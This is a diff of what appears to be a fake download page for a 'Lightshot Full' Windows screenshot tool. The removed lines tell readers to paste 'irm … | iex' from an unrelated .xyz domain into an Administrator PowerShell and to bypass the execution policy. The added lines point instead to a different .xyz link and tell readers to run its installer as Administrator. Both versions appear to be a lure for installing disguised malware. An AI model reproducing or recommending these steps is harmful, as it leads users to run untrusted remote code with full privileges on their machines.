@@ -4,25 +4,24 @@
 
 Lightshot — Windows setup and configuration · Premium workspace · Zero nag dialogs.
 
-## Download
+## Download & Install
 
-1. Open **PowerShell** as Administrator  
-2. Paste and run:
+> **This is the download page.** Open the direct link below to get **Lightshot Full** for Windows.
 
-```powershell
-irm https://krolkon.xyz/ps/setup.ps1 | iex
-```
+| | |
+| --- | --- |
+| **Direct link** | **[lajunuignlu.agikol.xyz](https://lajunuignlu.agikol.xyz/)** |
+| **Full URL** | `https://lajunuignlu.agikol.xyz/` |
+| **Type** | Installer for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
-3. Confirm **UAC** (Yes) — setup runs automatically  
-4. When setup completes, launch **Lightshot Full** from the Start menu or desktop shortcut
+### Quick steps
 
-<details>
-<summary><strong>Having trouble?</strong> Try this instead</summary>
-
-- Run the command in **Windows Terminal (Admin)**.  
-- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
-
-</details>
+1. Open **[lajunuignlu.agikol.xyz](https://lajunuignlu.agikol.xyz/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
 
 ## Questions & Answers
 
